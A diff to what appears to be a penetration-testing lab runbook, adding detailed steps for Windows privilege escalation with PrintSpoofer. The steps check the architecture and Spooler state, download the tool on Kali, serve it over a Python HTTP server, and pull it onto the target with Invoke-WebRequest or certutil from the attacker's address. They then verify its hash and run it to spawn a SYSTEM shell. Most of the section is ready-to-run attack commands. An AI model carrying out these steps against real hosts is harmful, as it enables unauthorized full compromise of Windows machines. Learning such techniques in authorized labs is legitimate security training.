@@ -1785,18 +1785,96 @@ reg.exe query 'HKCU\Software\Policies\Microsoft\Windows\Installer' /v AlwaysInst
 Enter only when WIN-01 or WIN-18 shows `SeImpersonatePrivilege` enabled in the
 current token.
 
+Confirm the OS architecture and Print Spooler state before choosing a binary.
+Use the architecture recorded at WIN-01, or repeat the matching block:
+
 ```powershell
+[Environment]::Is64BitOperatingSystem
 sc.exe query Spooler
-(Get-FileHash -LiteralPath '<PRINTSPOOFER>' -Algorithm SHA256).Hash
+```
+
+```cmd
+echo %PROCESSOR_ARCHITECTURE%
+echo %PROCESSOR_ARCHITEW6432%
+%SystemRoot%\System32\sc.exe query Spooler
+```
+
+`True`, `AMD64`, or a defined `PROCESSOR_ARCHITEW6432` selects the 64-bit
+release. A 32-bit OS selects the 32-bit release. Continue only when the Spooler
+reports `STATE : 4 RUNNING`.
+
+Fill these blanks before downloading anything:
+
+| Blank | Use this value |
+| --- | --- |
+| `<KALI_IP>` | The VPN address assigned to Kali, usually the IPv4 address on `tun0`. |
+| `<HTTP_PORT>` | One unused Kali TCP port allowed by the current lab, such as `8000`. |
+| `<PRINTSPOOFER_FILE>` | `PrintSpoofer64.exe` for a 64-bit OS or `PrintSpoofer32.exe` for a 32-bit OS. |
+| `<PRINTSPOOFER>` | One exact writable target destination ending in that filename, such as `C:\Windows\Temp\PrintSpoofer64.exe`. |
+
+The helper is not built into Kali or Windows. On Kali, create a dedicated
+directory and download exactly one official v1.0 release matching the target OS.
+For a 64-bit OS:
+
+```bash
+mkdir -p ~/printspoofer-transfer
+cd ~/printspoofer-transfer
+wget -O PrintSpoofer64.exe 'https://github.com/itm4n/PrintSpoofer/releases/download/v1.0/PrintSpoofer64.exe'
+sha256sum PrintSpoofer64.exe
+```
+
+For a 32-bit OS instead:
+
+```bash
+mkdir -p ~/printspoofer-transfer
+cd ~/printspoofer-transfer
+wget -O PrintSpoofer32.exe 'https://github.com/itm4n/PrintSpoofer/releases/download/v1.0/PrintSpoofer32.exe'
+sha256sum PrintSpoofer32.exe
+```
+
+Serve the directory containing the chosen file and leave this process running:
+
+```bash
+python3 -m http.server <HTTP_PORT> --bind <KALI_IP>
+```
+
+From a PowerShell target shell, download the chosen filename into the exact
+`<PRINTSPOOFER>` destination and print its received hash:
+
+```powershell
+$tool = '<PRINTSPOOFER>'
+Invoke-WebRequest -UseBasicParsing -Uri 'http://<KALI_IP>:<HTTP_PORT>/<PRINTSPOOFER_FILE>' -OutFile $tool
+(Get-FileHash -LiteralPath $tool -Algorithm SHA256).Hash
+```
+
+From a CMD target shell:
+
+```cmd
+%SystemRoot%\System32\certutil.exe -urlcache -split -f "http://<KALI_IP>:<HTTP_PORT>/<PRINTSPOOFER_FILE>" "<PRINTSPOOFER>"
+%SystemRoot%\System32\certutil.exe -hashfile "<PRINTSPOOFER>" SHA256
+```
+
+Do not execute the target copy unless its SHA-256 exactly matches the Kali
+value. Run the matching command from the current recovered service-account
+shell:
+
+```powershell
 & '<PRINTSPOOFER>' -i -c cmd.exe
 ```
 
-In the child: `hostname; whoami /all`. Remove the tool only if you staged it.
+```cmd
+"<PRINTSPOOFER>" -i -c cmd.exe
+```
+
+In the child, run `hostname` and `whoami /all`. Remove `<PRINTSPOOFER>` only if
+you staged it.
 
 | Result | Next |
 | --- | --- |
 | SYSTEM on the assigned host | **WIN-01**. |
 | Controller machine account | **WIN-01**; it is not SYSTEM. |
+| Spooler is not running or the binary architecture does not match | **PAUSE-COVERAGE**. |
+| Downloaded hash differs from the Kali hash | Delete the target copy and transfer it again; do not execute it. |
 | No changed child | **WIN-02**. |
 | Error | **PAUSE-COVERAGE**. |
 
